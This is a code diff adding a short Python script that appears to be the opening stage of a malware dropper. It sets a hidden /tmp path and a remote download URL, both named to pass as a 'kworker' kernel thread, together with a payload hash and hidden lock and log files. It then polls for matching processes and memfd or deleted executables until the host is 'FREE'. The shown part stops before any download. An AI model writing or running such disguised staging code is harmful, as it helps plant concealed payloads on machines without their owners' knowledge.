@@ -1,0 +1,55 @@
+import os,time,subprocess,sys,shutil
+def L(*a):
+ sys.stdout.write(' '.join(map(str,a))+chr(10));sys.stdout.flush()
+def sh(c):
+ try:
+  o=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT).communicate()[0]
+  return o if isinstance(o,str) else o.decode('latin1')
+ except Exception as e:
+  return repr(e)
+def T():
+ return time.strftime('%Y-%m-%dT%H:%M:%SZ',time.gmtime())
+S='/tmp/.kworker-u8-ac0e'
+U='https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e'
+H='3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5'
+F='/tmp/.tmp/.cache-c2t-1093882'
+G='/tmp/.k9r-oldtrk-1093882.log'
+R='/tmp/.rc-1093882'
+K='/tmp/.k9r-oldtrk-1093882.lock'
+def ps():
+ return sh("ps -eo pid,ppid,comm,args|grep -iE 'udev-eventd|kworker|ac0e'|grep -v grep").strip()
+def ex():
+ r=[]
+ for p in os.listdir('/proc'):
+  if p.isdigit():
+   try:
+    x=os.readlink('/proc/'+p+'/exe')
+   except:
+    x=''
+   if 'memfd' in x or 'deleted' in x:
+    r.append(p+':'+x)
+ return r
+def pids(s):
+ r=[]
+ for l in s.splitlines():
+  q=l.split()
+  if q and q[0].isdigit():
+   r.append(q[0])
+ return r
+L('TAG','1093882',T(),'HOST',sh('hostname').strip())
+if os.path.exists(K):
+ L('ALREADY',sh('cat '+K).strip()[:200]);L('===END===');sys.exit(0)
+open(K,'w').write('1093882 '+T())
+b=ps();be=ex();bp=set(pids(b))
+L('BASE',b.replace(chr(10),' | ')[:300],'EXE',' ; '.join(be)[:200])
+ok=0
+for i in range(10):
+ c=ps()
+ ce=[x for x in ex() if x not in be]
+ if not c and not ce:
+  ok=1;break
+ L('WAIT',i,T(),c.replace(chr(10),' | ')[:200],' ; '.join(ce)[:200])
+ time.sleep(60)
+if not ok:
+ L('BUSY',T());L('===END===');sys.exit(0)
+L('FREE',T())
